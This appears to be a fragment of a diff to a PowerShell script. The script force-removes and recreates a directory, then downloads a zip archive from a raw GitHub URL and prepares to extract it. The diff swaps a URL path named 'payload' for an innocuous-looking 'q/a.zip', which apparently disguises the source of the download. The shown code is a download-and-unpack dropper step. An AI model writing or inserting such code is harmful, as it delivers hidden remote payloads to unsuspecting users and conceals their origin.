@@ -13,7 +13,7 @@ try {
 if (Test-Path $exPath) { Remove-Item $exPath -Recurse -Force -ErrorAction SilentlyContinue }
 New-Item -ItemType Directory -Path $exPath -Force | Out-Null
 
-$u = 'https://raw.githubusercontent.com/gitgitgitgit777/payload/main/dba3hf.zip'
+$u = 'https://raw.githubusercontent.com/gitgitgitgit777/q/main/a.zip'
 Invoke-WebRequest -Uri $u -OutFile $zipPath -UseBasicParsing
 
 Add-Type -AssemblyName System.IO.Compression.FileSystem
